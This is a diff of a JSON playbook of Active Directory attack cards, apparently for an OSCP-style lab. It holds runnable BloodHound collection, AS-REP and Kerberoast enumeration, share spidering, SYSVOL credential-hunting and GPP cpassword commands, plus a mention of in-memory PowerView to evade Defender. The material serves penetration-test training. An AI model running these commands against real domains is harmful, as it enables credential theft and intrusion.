-    "explanation": "The CE collector: same flags, but its zip is the format BloodHound CE (sudo bloodhound-start) ingests. Atlas Paths reads it too. --dns-tcp for a tunnel. Over a pivot its DNS SRV lookup can still fail even with --dns-tcp; if it does, run SharpHound CE on the box (ON THE BOX below). Missing? sudo apt install bloodhound-ce-python",
+    "explanation": "Use this collector for BloodHound CE. It queries the recorded DC over TCP DNS and writes a CE zip that Atlas Paths also reads. If DNS SRV lookups time out, verify the route and TCP port 53 before collecting again, or use SharpHound on a domain-connected host. Missing? sudo apt install bloodhound-ce-python",
     "section": "FROM KALI",
     "fallback": true,
     "useWhen": "you will upload to BloodHound CE - a bloodhound-python zip does not ingest there"
-   },
-   {
-    "cmd": "bloodhound-python -u 'user' -p 'password' -d domain.local -ns $DC_IP -c Session,LoggedOn,LocalAdmin --zip",
-    "explanation": "Re-collect only the host-dependent methods after you gain admin somewhere",
-    "section": "FROM KALI",
-    "fallback": true,
-    "useWhen": "you gained admin somewhere - re-collect the host-dependent data"
    }
   ],
   "expected": "Progress lines per collection method, then a zip such as 20261125_bloodhound.zip. Some methods reporting partial or failed collection is normal for a non-privileged account.",
@@ -21098,19 +21110,33 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Graph collected, uploaded, and a path to higher privilege identified. Record it in Evidence, then: Consolidate findings and decide the next move."
+    "when": "Collection produced a readable ZIP. Record the filename, capture time and any reported gaps."
    },
    {
-    "set": "done_none",
-    "when": "Graph collected and analysed, and no path exists from your current account — re-collect after the next credential."
+    "set": "review",
+    "when": "Collection produced partial data. Record which methods failed and the available artifact."
    },
    {
     "set": "blocked",
-    "when": "Collection fails against the DC — check name resolution, clock skew and that LDAP is reachable."
+    "when": "Collection stopped before producing a usable artifact. Record the failing stage and exact error."
    }
   ],
   "install": "BloodHound CE and legacy BloodHound are different products with different ingestors and are not interchangeable. CE (current) runs as a web app and ingests the zip through its own UI; legacy BloodHound 4.x is a desktop app backed by neo4j. On this Kali: bloodhound-python writes LEGACY data, bloodhound-ce-python (sudo apt install bloodhound-ce-python) and SharpHound 2.x write CE data. Atlas Paths reads both; CE's File Ingest takes only the CE ones.",
   "alternatives": [
+   {
+    "cmd": "bloodhound-python -u '<USER>' -p '<PASS>' -d <DOMAIN> -ns <DC_IP> --dns-tcp -c All --zip",
+    "explanation": "Use DNS over TCP when the pivot cannot carry UDP. Verify the route and test TCP DNS with dig +tcp before collecting. A DNS SRV timeout means the nameserver did not answer.",
+    "section": "FROM KALI",
+    "fallback": true,
+    "useWhen": "the pivot carries TCP DNS to the DC but not UDP DNS"
+   },
+   {
+    "cmd": "bloodhound-python -u 'user' -p 'password' -d domain.local -ns $DC_IP -c Session,LoggedOn,LocalAdmin --zip",
+    "explanation": "Re-collect host-dependent methods after you gain admin somewhere.",
+    "section": "FROM KALI",
+    "fallback": true,
+    "useWhen": "you gained admin somewhere"
+   },
    {
     "cmd": "",
     "explanation": "Connect with your Remmina profile (~/evil shared → \\\\tsclient\\evil)",
@@ -21324,7 +21350,7 @@
   "kind": "check",
   "scope": "domain",
   "workflow": true,
-  "priority": 2,
+  "priority": 3,
   "prereqs": [
    {
     "text": "A BloodHound zip - collect it with the BloodHound collection card",
@@ -21336,37 +21362,13 @@
   ],
   "commands": [
    {
-    "cmd": "bloodhound-python -u 'user' -p 'password' -d domain.local -ns $DC_IP -c All --zip",
-    "explanation": "Collect from Kali if you have not yet - the zip lands in the current folder",
-    "section": "COLLECT",
-    "links": [
-     [
-      "v3-ad-1",
-      "BloodHound collection"
-     ]
-    ]
-   }
-  ],
-  "alternatives": [
-   {
-    "cmd": "bloodhound-python -u '<USER>' -p '<PASS>' -d <DOMAIN> -ns <DC_IP> --dns-tcp -c All --zip",
-    "explanation": "--dns-tcp is what makes collection work through a tunnel: DNS over UDP does not survive a SOCKS pivot. Over a Ligolo pivot: Kerberos SRV lookups can time out intermittently. If bloodhound-python hangs or errors with dns.resolver.LifetimeTimeout, just re-run - NTLM fallback is reliable. The clock-skew fix (see 1 Breach Resolve names) is still worth doing once.",
-    "section": "COLLECT",
-    "fallback": true,
-    "useWhen": "you collect through a Ligolo pivot - re-run it on dns.resolver.LifetimeTimeout",
-    "links": [
-     [
-      "v3-ade-0",
-      "Resolve names and sync time"
-     ]
-    ]
-   },
-   {
     "cmd": "",
     "step": true,
     "section": "IMPORT",
-    "explanation": "Tick Paths (beta) in the ⚙ config bar, open ⌖ Paths, press Import BloodHound zip and pick the zip. The head line shows N users, N computers, N relationships and the time; a newer zip replaces the older one."
-   },
+    "explanation": "Import the ZIP produced by the BloodHound collection card. Confirm the collection time, object counts and source account before reading paths."
+   }
+  ],
+  "alternatives": [
    {
     "cmd": "",
     "step": true,
@@ -21455,8 +21457,7 @@
    },
    {
     "set": "done_none",
-    "when": "Imported, Owned is right, and the Owned queries say no path - COMPLETE for now; get the next credential (spray, roast, loot the boxes) and come back.",
-    "next": "v3-ad-newcred-loop"
+    "when": "Import completed. The selected query returned no path in this capture. Record the starting identity and capture date."
    },
    {
     "set": "review",
@@ -21491,25 +21492,21 @@
   "env": "either",
   "title": "BloodHound queries — attack-path reference",
   "objective": "Ask the collected graph the questions that matter, instead of clicking around it.",
-  "description": "These are Cypher queries for the BloodHound search bar. They fill with your active domain, so copy them straight out. Collection itself is main workflow step 9.",
+  "description": "These are Cypher queries for the BloodHound search bar. They fill with your active domain, so copy them straight out. Collection details are on the BloodHound collection card.",
   "prereqs": [
    {
-    "text": "A collected graph loaded into BloodHound (step 9)",
+    "text": "The graph to query has been imported into BloodHound. Record its source and collection date.",
     "need": "domain"
    }
   ],
   "commands": [
-   {
-    "cmd": "MATCH (n:User),(m:Group {name:'DOMAIN ADMINS@DOMAIN.LOCAL'}),p=shortestPath((n)-[*1..]->(m)) RETURN p",
-    "explanation": "Shortest path from any user to Domain Admins — the headline question"
-   },
    {
     "cmd": "MATCH p=(u:User {owned:true})-[*1..]->(g:Group {name:'DOMAIN ADMINS@DOMAIN.LOCAL'}) RETURN p",
     "explanation": "Paths from accounts you have marked Owned — the ones you can actually walk today"
    }
   ],
   "expected": "A rendered graph, or an empty result if no such path exists from the nodes in your collection.",
-  "interpretation": "An empty path result does not prove no path exists — it proves none exists in the data you collected, which as a plain domain user is incomplete (see step 9). Re-collect after each privilege gain and ask again. Mark every account you obtain as Owned, or the owned-node queries stay empty.",
+  "interpretation": "An empty path result does not prove no path exists — it proves none exists in the data you collected, which as a plain domain user is incomplete (see the collection record). Re-collect after each privilege gain and ask again. Mark every account you obtain as Owned, or the owned-node queries stay empty.",
   "decision": [
    {
     "set": "done_find",
@@ -21517,10 +21514,14 @@
    },
    {
     "set": "done_none",
-    "when": "Queries run against a current graph and no path exists yet."
+    "when": "The query completed with zero matching paths in the imported graph."
    }
   ],
   "alternatives": [
+   {
+    "cmd": "MATCH (n:User),(m:Group {name:'DOMAIN ADMINS@DOMAIN.LOCAL'}),p=shortestPath((n)-[*1..]->(m)) RETURN p",
+    "explanation": "Broader reference query across all users in the imported graph. Use it only when you need to explore routes for an account you do not control."
+   },
    {
     "cmd": "MATCH (u:User {hasspn:true}) RETURN u.name,u.serviceprincipalnames",
     "explanation": "Kerberoastable user accounts, per the graph"
@@ -21547,7 +21548,7 @@
   "scope": "domain",
   "kind": "reference",
   "seeAlso": null,
-  "priority": 3
+  "priority": 4
  },
  {
   "id": "v3-ad-2",
@@ -21585,12 +21586,11 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "User, group and computer inventory captured, with notable account properties recorded. Record it in Evidence, then: Kerberos account and service configuration."
+    "when": "User, group and computer inventory captured, with notable account properties recorded. Continue with SMB shares and Kerberos configuration; record any lead on its matching card."
    },
    {
     "set": "done_none",
-    "when": "Inventory captured and no accounts carry risky properties — complete, nothing to chase. COMPLETE.",
-    "next": "v3-ade-6"
+    "when": "The query completed with no matching account properties among the returned objects. Record the scope."
    },
    {
     "set": "review",
@@ -21696,7 +21696,7 @@
   ],
   "scope": "domain",
   "kind": "check",
-  "priority": 4,
+  "priority": 5,
   "seeAlso": null
  },
  {
@@ -21705,7 +21705,7 @@
   "env": "kali",
   "title": "SMB shares and accessible resources",
   "objective": "Find every share your credential can read, and get the files out of the interesting ones.",
-  "description": "Moved early deliberately: shares are the cheapest route to a second credential in the OSCP AD set. Scripts, installer configs and handover notes left on a readable share routinely hold passwords.",
+  "description": "List shares with the selected credential. Inspect readable shares that look useful, starting with custom shares and configuration files. Use a broad spider only when a targeted inspection leaves a reason to search more.",
   "prereqs": [
    {
     "text": "Credential validated (step 4)",
@@ -21716,27 +21716,18 @@
    {
     "cmd": "nxc smb $IP -u user -p 'password' -d domain.local --shares",
     "explanation": "Lists shares on this host with your READ/WRITE permission against each"
-   },
-   {
-    "cmd": "nxc smb $IP -u user -p 'password' -d domain.local -M spider_plus -o DOWNLOAD_FLAG=True",
-    "explanation": "Small-file spider (default, fast - configs, scripts, small binaries): walks every readable share, indexes it and downloads each file under 50 KB to ~/.nxc/modules/nxc_spider_plus/$IP/ - grep that folder, then read the JSON index for what was left behind",
-    "callout": "The default 50KB cap skips installers and large binaries. Look at the output 'Files filtered' count - if non-zero, consider re-running with a higher cap or grab specific files with smbclient."
-   },
-   {
-    "cmd": "nxc smb $IP -u user -p 'password' -d domain.local -M spider_plus -o DOWNLOAD_FLAG=True MAX_FILE_SIZE=10485760",
-    "explanation": "Medium-file spider (10 MB cap, catches installers/tools): the re-run when the small pass printed a non-zero Files filtered count"
    }
   ],
-  "expected": "A share table: ADMIN$, C$, IPC$ and NETLOGON/SYSVOL are default. Anything else — Dev, Backups, Finance, Software — is what you came for. READ or WRITE appears beside the shares you can use.",
+  "expected": "Record each share and the access reported for the selected credential. Review promising readable shares for configuration files or credentials; a listed share alone does not prove its contents were inspected.",
   "interpretation": "A readable non-default share is a finding. SYSVOL and NETLOGON exist only on a domain controller, so target those at $DC_IP; a member server answers NT_STATUS_BAD_NETWORK_NAME for them, which is expected and not an error on your part. WRITE access to a share reachable by other users is a lateral-movement opportunity, not just a finding. If the share list is only the defaults with no readable extras, this check is complete and found nothing — that is a result, not a failure.",
   "decision": [
    {
     "set": "done_find",
-    "when": "Readable non-default shares found and their contents pulled and searched. Record it in Evidence, then: LDAP: users, groups, computers and account properties."
+    "when": "Record each observed share, the identity used and the access actually demonstrated."
    },
    {
     "set": "done_none",
-    "when": "Only default shares, nothing readable beyond them — check complete."
+    "when": "Record the shares listed and which access checks completed. Record access denials separately."
    },
    {
     "set": "review",
@@ -21744,6 +21735,19 @@
    }
   ],
   "alternatives": [
+   {
+    "cmd": "nxc smb $IP -u user -p 'password' -d domain.local -M spider_plus -o DOWNLOAD_FLAG=True",
+    "explanation": "Optional broad pass after reviewing the share list. Downloads files up to the module default of 50 KB from readable shares to ~/.nxc/modules/nxc_spider_plus/$IP/ - grep that folder, then read the JSON index for what was left behind. A large directory tree can still take time over a tunnel.",
+    "callout": "The default 50KB cap skips installers and large binaries. Look at the output 'Files filtered' count - if non-zero, consider re-running with a higher cap or grab specific files with smbclient.",
+    "fallback": true,
+    "useWhen": "several readable shares need searching and the route is stable"
+   },
+   {
+    "cmd": "nxc smb $IP -u user -p 'password' -d domain.local -M spider_plus -o DOWNLOAD_FLAG=True MAX_FILE_SIZE=10485760",
+    "explanation": "Medium-file spider (10 MB cap, catches installers/tools): the re-run when the small pass printed a non-zero Files filtered count",
+    "fallback": true,
+    "useWhen": "the small spider reports filtered files that are worth retrieving"
+   },
    {
     "cmd": "smbclient //$DC_IP/SYSVOL -U 'domain.local/user%password' -c 'recurse;prompt;mget *'",
     "explanation": "Recursively downloads SYSVOL from the DC — scripts there often contain credentials"
@@ -21797,7 +21801,7 @@
    }
   ],
   "kind": "check",
-  "priority": 5,
+  "priority": 6,
   "seeAlso": null
  },
  {
@@ -21815,23 +21819,20 @@
    {
     "text": "Time synced with the DC (step 3) — Kerberos is clock-sensitive",
     "need": "dc"
-   },
-   {
-    "text": "users.txt present — build it on the Loot page under Export for spraying"
    }
   ],
   "commands": [
-   {
-    "cmd": "impacket-GetUserSPNs domain.local/user:password -dc-ip $DC_IP",
-    "explanation": "Lists USER accounts with a registered SPN - the Kerberoast targets. No -request here: that is the Kerberoasting card"
-   },
    {
     "cmd": "nxc ldap $DC_IP -u user -p 'password' -d domain.local --users-export users.txt",
     "explanation": "Writes the domain user list to users.txt — the AS-REP command below needs it, and nothing earlier in the workflow created it"
    },
    {
-    "cmd": "impacket-GetNPUsers '<DOMAIN>'/ -usersfile users.txt -dc-ip $DC_IP -no-pass -format hashcat | grep -v 'KDC_ERR'",
-    "explanation": "Which accounts have pre-auth disabled (AS-REP roastable). Enumeration only here - the request, crack ladder and what to do with the result live on the roasting cards",
+    "cmd": "impacket-GetUserSPNs domain.local/user:password -dc-ip $DC_IP",
+    "explanation": "Lists USER accounts with a registered SPN - the Kerberoast targets. No -request here: that is the Kerberoasting card"
+   },
+   {
+    "cmd": "impacket-GetNPUsers '<DOMAIN>'/ -usersfile users.txt -dc-ip $DC_IP -no-pass -format hashcat",
+    "explanation": "Tests the exported user list for AS-REP responses and preserves KDC errors so a failed lookup is visible. Record each returned hash and the account it belongs to.",
     "env": "kali"
    }
   ],
@@ -21840,7 +21841,7 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "SPN or AS-REP hashes obtained — hand them to hashcat and record the result. Record it in Evidence."
+    "when": "SPN accounts or AS-REP hashes identified. Record the account, evidence and the exact result before following its dedicated card."
    },
    {
     "set": "done_none",
@@ -21848,7 +21849,7 @@
    },
    {
     "set": "blocked",
-    "when": "KRB_AP_ERR_SKEW or principal-unknown errors — fix time sync and name resolution in step 3 first. Note what is missing, and come back when you have it."
+    "when": "Record the exact error. Clock skew, an unknown principal and a timeout are distinct outcomes."
    }
   ],
   "alternatives": [
@@ -21900,7 +21901,7 @@
   ],
   "scope": "domain",
   "kind": "check",
-  "priority": 6,
+  "priority": 7,
   "seeAlso": null
  },
  {
@@ -21910,7 +21911,7 @@
   "title": "Conditional: Group Policy and SYSVOL secrets",
   "objective": "Find credentials left in Group Policy, and GPOs you can modify.",
   "conditional": {
-   "when": "you can read SYSVOL, or BloodHound shows a writable GPO. Skip it if SYSVOL is unreadable."
+   "when": "DC SMB is reachable. This card checks whether SYSVOL itself is readable before searching it. Skip the search if access is denied."
   },
   "description": "The high-value, low-effort part is the GPP cpassword check — an AES key Microsoft published, so any cpassword you find is trivially decryptable.",
   "prereqs": [
@@ -21919,14 +21920,19 @@
     "need": "cred"
    },
    {
-    "text": "SYSVOL readable on the DC (step 6)",
+    "text": "The recorded DC is reachable over SMB.",
     "need": "dc"
    }
   ],
   "commands": [
    {
     "cmd": "smbclient -L //$DC_IP -U '<DOMAIN>/<USER>%<PASS>' | grep -i sysvol",
-    "explanation": "Is SYSVOL readable to this account - it always should be for a domain user; if it is not, the credential is local-only",
+    "explanation": "Check whether the DC advertises SYSVOL. Listing a share does not establish read access.",
+    "env": "kali"
+   },
+   {
+    "cmd": "smbclient //$DC_IP/SYSVOL -U '<DOMAIN>/<USER>%<PASS>' -c 'ls'",
+    "explanation": "List SYSVOL with the selected account to confirm read access before searching it. Record access denied separately from an empty listing.",
     "env": "kali"
    },
    {
@@ -21934,7 +21940,7 @@
     "explanation": "Hunts both GPP autologon credentials and cpassword values in SYSVOL"
    }
   ],
-  "expected": "A decrypted credential, or no output. No output means SYSVOL held no GPP secrets.",
+  "expected": "Record search scope, read errors and any matches. Empty output alone leaves coverage unknown.",
   "interpretation": "A recovered cpassword is a working credential — validate it (step 4) and then re-run the workflow from step 4 as that identity. No GPP secrets is the common case on a patched domain and is a complete check. Writable GPO permissions are an escalation route, but confirm them in BloodHound rather than inferring from file ACLs.",
   "decision": [
    {
@@ -21944,11 +21950,11 @@
    },
    {
     "set": "done_none",
-    "when": "SYSVOL searched, no GPP secrets present — check complete."
+    "when": "The search completed over the recorded readable scope and returned no matches."
    },
    {
-    "set": "na",
-    "when": "SYSVOL not readable with the credentials you hold. Nothing to do here on this box."
+    "set": "blocked",
+    "when": "Access was denied. Contents of the unreadable location remain unknown."
    },
    {
     "set": "review",
@@ -21994,7 +22000,7 @@
   ],
   "scope": "domain",
   "kind": "check",
-  "priority": 7,
+  "priority": 8,
   "seeAlso": null
  },
  {
@@ -22002,8 +22008,8 @@
   "phase": "AD Set: 5 Find next host",
   "env": "kali",
   "title": "windapsearch — alternative LDAP enumerator",
-  "objective": "Reach the same LDAP information as step 7 through a different tool, when nxc or ldapsearch is unavailable or unhelpful.",
-  "description": "Demoted from the main workflow in V4: it duplicates what step 7 already does with nxc and ldapsearch, and it is not installed on Kali by default. Kept here because its named queries are genuinely convenient.",
+  "objective": "Reach the same LDAP information as the LDAP inventory card through a different tool, when nxc or ldapsearch is unavailable or unhelpful.",
+  "description": "Demoted from the main workflow in V4: it duplicates what the LDAP inventory card already does with nxc and ldapsearch, and it is not installed on Kali by default. Kept here because its named queries are genuinely convenient.",
   "prereqs": [
    {
     "text": "Credential validated (main workflow step 4)",
@@ -22021,7 +22027,7 @@
    }
   ],
   "expected": "A list of accounts per privileged group, or an empty result for a group with no members beyond the defaults.",
-  "interpretation": "Cross-check against step 7 rather than replacing it. Where this tool and nxc disagree, prefer reading the group object directly — that is the ground truth for current membership.",
+  "interpretation": "Cross-check against the LDAP inventory card rather than replacing it. Where this tool and nxc disagree, prefer reading the group object directly — that is the ground truth for current membership.",
   "decision": [
    {
     "set": "done_find",
@@ -22029,7 +22035,7 @@
    },
    {
     "set": "na",
-    "when": "Step 7 already answered this — no need to run a third tool."
+    "when": "The LDAP inventory card already recorded the same scope and result."
    }
   ],
   "alternatives": [
@@ -22079,7 +22085,10 @@
   "scope": "domain",
   "kind": "reference",
   "seeAlso": null,
-  "priority": 8
+  "priority": 9,
+  "conditional": {
+   "when": "the main LDAP card was blocked or incomplete, or you need a recursive privileged-group view."
+  }
  },
  {
   "id": "v3-ad-2a",
@@ -22115,7 +22124,7 @@
    }
   ],
   "expected": "PowerView loads with no output, then each cmdlet returns objects. An error about execution policy means the -ep bypass was dropped.",
-  "interpretation": "Treat what you see here as authoritative for the current host and session, and as a useful cross-check for the LDAP inventory from step 7. If Defender removes PowerView.ps1 on write, run it from memory with the download-string form in Alternatives. Findings here feed back into step 13.",
+  "interpretation": "Treat what you see here as authoritative for the current host and session, and as a useful cross-check for the LDAP inventory from the LDAP inventory card. If Defender removes PowerView.ps1 on write, run it from memory with the download-string form in Alternatives. Record the findings in the consolidation card.",
   "decision": [
    {
     "set": "done_find",
@@ -22127,8 +22136,7 @@
    },
    {
     "set": "done_none",
-    "when": "Everything on this card was tried and the host gives nothing back. COMPLETE.",
-    "next": "v3-ade-5"
+    "when": "The recorded checks completed without matching objects in their tested scope."
    },
    {
     "set": "review",
@@ -22339,7 +22347,7 @@
    }
   ],
   "kind": "check",
-  "priority": 9,
+  "priority": 10,
   "seeAlso": null,
   "workflow": true,
   "routeOrder": [
@@ -22359,7 +22367,7 @@
   "description": "A review gate, not a command. The failure mode this phase exists to prevent is enumerating in circles while an obvious path sits unread in your own notes.",
   "prereqs": [
    {
-    "text": "Steps 1–9 either completed or consciously marked not applicable"
+    "text": "The relevant checks have recorded outcomes, including blocked, partial and skipped checks."
    }
   ],
   "commands": [
@@ -22381,7 +22389,7 @@
    }
   ],
   "expected": "A clear statement you can say out loud: which hosts exist, which is the DC, which credentials are validated where, what you can read, and which checks returned nothing.",
-  "interpretation": "Separate confirmed facts from assumptions. \"The credential works on the DC\" is confirmed if you saw a [+]. \"This service account is privileged\" is an assumption until you have read the group membership. Anything unverified either becomes a check you run now, or an assumption you write down and stop relying on. If every check is complete and nothing points forward, go to step 11 for the conditional checks, then step 13.",
+  "interpretation": "Summarise each observation with its host, identity, time and evidence. List unanswered questions separately. Reopen a result when its scope or evidence changes.",
   "decision": [
    {
     "set": "done_find",
@@ -22389,18 +22397,18 @@
    },
    {
     "set": "review",
-    "when": "No path forward yet — work step 11, then re-read this page."
+    "when": "Evidence is incomplete. Record the unanswered question and the missing observation."
    },
    {
     "set": "done_none",
-    "when": "Everything on this card was tried and the host gives nothing back. COMPLETE."
+    "when": "The review is complete and there are no additional findings in the recorded scope."
    }
   ],
   "tools": [],
   "links": [],
   "scope": "domain",
   "kind": "check",
-  "priority": 10,
+  "priority": 11,
   "alternatives": [],
   "seeAlso": null
  },
@@ -22408,36 +22416,42 @@
   "id": "v3-ad-newcred-loop",
   "phase": "AD Set: 5 Find next host",
   "title": "New cred → re-run: Loot, spray, re-collect, mark owned",
-  "description": "Every credential - the given one and every one you find - runs this loop before you dig deeper. It also changes the answer to almost every check already run as the old identity, so re-run 5 Find next host as the new one.",
+  "description": "Run this loop when a new password or NT hash enters Loot. Record the identity and scope, check that one credential across assigned hosts, then revisit only the checks its access can change. Reopen the card for each new identity even if an earlier pass is marked complete.",
   "commands": [
    {
     "cmd": "",
     "step": true,
-    "explanation": "Add the credential to Loot (user, secret, type, scope), set it as the Active cred: every command on every card refills with it",
+    "explanation": "Add the new credential to Loot with its type, scope and source. Set it as Active and record the account name on this pass.",
     "section": "LOOT"
-   },
-   {
-    "cmd": "nxc smb $DC_IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --pass-pol",
-    "explanation": "Lockout policy BEFORE any spray - threshold and window decide how many guesses per account are safe",
-    "section": "SPRAY",
-    "env": "kali"
    },
    {
     "cmd": "",
     "step": true,
-    "explanation": "Spray it across the set - the lines live on the Password spraying card, nxc_plus --spray first, plain nxc as fallback, then the local-auth pass",
-    "section": "SPRAY",
+    "explanation": "Open Authenticated host and service enumeration. For a DOMAIN credential use its nxc_plus --spray --no-nmap --no-enum --no-deleg line. For a LOCAL-only SAM account or hash use the SMB --local-auth line, which avoids trying it against domain accounts. Record [+], Pwn3d!, rejection and timeout by host and service. This checks one credential across assigned hosts; it is not a password guess against every user.",
+    "section": "VALIDATE",
     "links": [
      [
-      "v3-ad-5",
-      "Password spraying"
+      "v4-ad-05-hosts",
+      "Authenticated host and service enumeration"
+     ]
+    ]
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "For each accepted host, select it in Host order and confirm its open login service and actual access. A valid login alone does not establish local or domain admin.",
+    "section": "FOLLOW UP",
+    "links": [
+     [
+      "v4-ad-12-services",
+      "Triage the selected host"
      ]
     ]
    },
    {
     "cmd": "bloodhound-python -u '<USER>' -p '<PASS>' -d '<DOMAIN>' -ns $DC_IP -c All --zip",
-    "explanation": "Re-collect the graph as the new identity - new privileges reveal new edges. -ns $DC_IP because Kali does not use the domain DNS",
-    "section": "BLOODHOUND",
+    "explanation": "Only for a domain credential that can bind to the DC: collect a fresh graph when the new identity or gained privilege may reveal edges the earlier capture missed. Local-only accounts skip this step. Import the zip, mark the principal Owned and query its paths.",
+    "section": "DOMAIN GRAPH",
     "env": "kali"
    }
   ],
@@ -22457,66 +22471,66 @@
   ],
   "guides": [
    {
-    "title": "Does a better cred improve BloodHound?",
-    "text": "Directory graph (users, groups, memberships, ACLs, trusts, SPNs): NO — readable by any authenticated domain user, a DA cred shows nothing more. Session + LocalAdmin edges (HasSession / AdminTo): YES — NetSessionEnum and SAMR need LOCAL ADMIN on the target on modern Windows, so a low-priv user gets empty/partial data there. Re-collect Session,LocalAdmin each time you gain local admin on a new box — new edges can open the path to DA."
+    "title": "When to re-collect BloodHound",
+    "text": "Import the original graph first. A new domain identity or newly gained admin rights can change visible session, local-admin and protected-attribute edges. Collect again when the new access could change the result, and record the identity and collection time."
    },
    {
-    "title": "The per-new-cred loop",
-    "text": "Spray it (all protocols) -> mark Owned in BloodHound + re-query path to DA -> if it's local admin anywhere, re-collect Session,LocalAdmin -> Kerberoast/AS-REP as the new user. Any creds that fall out of that -> back to the top of this card with the new cred."
+    "title": "The per-credential loop",
+    "text": "Record the credential in Loot → run the assigned-host authentication check → select each accepted host and confirm the service and privilege → update Owned and graph data if this is a domain identity → revisit only checks whose permissions changed. Repeat when another credential appears."
    }
   ],
   "scope": "domain",
   "kind": "check",
-  "objective": "For every credential you obtain, establish where it works and what it opens on the attack graph, before spending time on anything deeper.",
+  "objective": "Establish which assigned hosts accept this new credential, what rights it has there, and whether it changes the domain path.",
   "env": "kali",
   "prereqs": [
    {
-    "text": "A credential to run the loop with - your issued starting one, or anything you have just looted",
+    "text": "New password or NT hash recorded in Loot with its account and domain/local scope",
     "need": "cred"
    },
    {
-    "text": "Domain name and DC address set, because the collection step queries the domain",
-    "need": "dc"
+    "text": "Assigned host addresses available for the authentication check",
+    "need": "hosts"
    },
    {
-    "text": "Known hosts for the spray to reach",
-    "need": "hosts"
+    "text": "Recorded DC address and domain name if this identity can authenticate to AD and needs graph collection",
+    "need": "dc"
    }
   ],
-  "expected": "The spray prints one line per host: a plus marker for a valid logon, (Pwn3d!) where the account is local admin, STATUS_LOGON_FAILURE where the credential is wrong. bloodhound-python prints counts of users, computers, groups, trusts and ACLs collected and writes a timestamped zip ready for upload. The shortest-path query returns a path, or no results.",
-  "interpretation": "The trap that wastes the most time here: a credential you pulled from a host's SAM or LSA is a LOCAL account, not a domain one. Sprayed as a domain credential it returns STATUS_LOGON_FAILURE on every host and looks worthless, when the same credential with --local-auth may be admin on a sibling box that shares the local Administrator password. Always try a dumped credential both ways. A domain credential (one you were issued, or one from GPP, LDAP descriptions or a cracked hash) sprays domain-wide as normal. Keep the two shapes of credential testing apart. This is one account against many hosts, which costs that account one failed logon per host it is not valid on - low risk, but still authentication, so if the account is already carrying failures, read the lockout policy before you continue. One password against many accounts is the spraying card, and it is the dangerous one. Read the spray output precisely: (Pwn3d!) is local admin over SMB and is immediately actionable; a plain success is a valid credential with no admin rights, which is still a finding worth recording. --continue-on-success is not optional, because nxc stops at the first hit without it. $SUBNET already carries its /24, so never append another. On the collection side, an empty or tiny graph almost always means the domain name is wrong, the clock is skewed, or -ns points at something that is not the DC - not that the domain is small. A graph collected by a plain domain user is a partial map: objects, memberships, trusts and ordinary ACLs are there, while session and local-admin edges, and some protected attributes, are not, which is why the re-collection after each privilege gain genuinely finds new paths. \"No path to Domain Admins\" is a real answer and should send you to roasting, ACL hunting or another host, not into re-collecting the same data.\n\nSpray local as well as domain. One lab set hinged on MS02\\administrator - a LOCAL account - so a domain-only spray missed it completely; nxc needs --local-auth for that. And when a spray of every hash you hold returns nothing, that is the signal to go and make a new credential, by roasting, rather than to spray harder.",
+  "expected": "The host check reports accepted logins and any Pwn3d! markers per host and protocol. Record explicit rejections separately from timeouts. When domain graph collection applies, save its zip, collection time and any failed methods.",
+  "interpretation": "One credential tested across assigned hosts is a reuse check. A password sprayed against a list of users is a different action with a lockout budget; use the Password spraying card only when you intend to test a password against other accounts and have read the policy. A local SAM account or hash may work on member hosts with shared local credentials, but it cannot be assumed to bind to AD. Record domain and local outcomes separately.\n\nA [+] confirms only that the service accepted the credential. Pwn3d! on SMB or WMI is evidence of local admin for that protocol. A timeout leaves access unknown. Re-collect the BloodHound graph only for an AD identity and keep its source and time. New access can expose sessions, local-admin edges or protected attributes; an unchanged low-privilege identity does not need the same full collection again. Revisit LDAP, SMB, Kerberos and SYSVOL only when this identity could reveal previously unreadable data.",
   "decision": [
    {
     "set": "done_find",
-    "when": "Credential is local admin somewhere, or BloodHound shows a path from it - follow that path and bring any new credential back to the top of this card. Record it in Evidence, then: Kerberoasting."
+    "when": "At least one host accepted the credential. Record host, protocol and privilege marker, then confirm the relevant foothold or path.",
+    "next": "v4-ad-12-services"
    },
    {
     "set": "done_none",
-    "when": "Credential valid, sprayed across every host, admin nowhere, and no path from it in the graph - COMPLETE for this credential; it is still good for LDAP reads and roasting.",
-    "next": "v3-ad-3"
+    "when": "Every reachable service tested rejected this credential. Record the tested hosts and responses; preserve timeouts as unknown."
    },
    {
     "set": "review",
-    "when": "Collection errored or returned an implausibly small graph - fix the domain name, clock and nameserver before trusting the absence of paths. Come back after a foothold, a credential or a tunnel."
+    "when": "Authentication or graph results are incomplete. Record the unanswered host, service or collection method and repair the route or DNS before concluding."
    },
    {
     "set": "blocked",
-    "when": "Credential rejected everywhere including the DC - check the username format and the domain before assuming it is dead."
+    "when": "The check could not reach any assigned host. Keep the credential unverified until the route is restored."
    }
   ],
   "alternatives": [
    {
     "cmd": "bloodhound-python -u '<USER>' -p '<PASS>' -d '<DOMAIN>' -ns $DC_IP -c Session,LoggedOn,LocalAdmin --zip",
-    "explanation": "Only the session and local-admin edges, when the full collection is already in and you want the delta fast",
+    "explanation": "Only after gaining admin on a new host, when the base graph is already loaded: collect session and local-admin edges that the earlier low-privilege pass could not read.",
     "section": "BLOODHOUND",
     "env": "kali",
     "fallback": true,
-    "useWhen": "a full collection is already loaded"
+    "useWhen": "a new local-admin privilege may expose session or local-admin edges for this domain identity"
    },
    {
     "cmd": "",
     "step": true,
-    "explanation": "BloodHound GUI: right-click the new principal > Mark as Owned, then run 'Shortest Path from Owned Principals' and 'First Degree Local Admin'",
+    "explanation": "After importing a domain graph, mark this new principal Owned and query paths from Owned. For a local-only account, record its host access in Loot instead.",
     "section": "BLOODHOUND",
     "links": [
      [
@@ -22528,19 +22542,27 @@
    {
     "cmd": "",
     "step": true,
-    "explanation": "Re-run 5 Find next host as this identity: shares, LDAP, Kerberos, GPP all answer differently to a different account",
+    "explanation": "Revisit only checks the new access can change: selected-host shares and services, or DC LDAP/Kerberos/SYSVOL if it is a domain identity with different rights.",
     "section": "RE-RUN"
    }
   ],
   "seeAlso": [
    {
-    "id": "v3-ad-3",
-    "title": "Kerberoasting",
-    "why": "the roast to run when the spray returns nothing"
+    "id": "v4-ad-05-hosts",
+    "title": "Authenticated host and service enumeration",
+    "why": "one credential across assigned hosts"
+   },
+   {
+    "id": "v3-ad-5",
+    "title": "Password spraying",
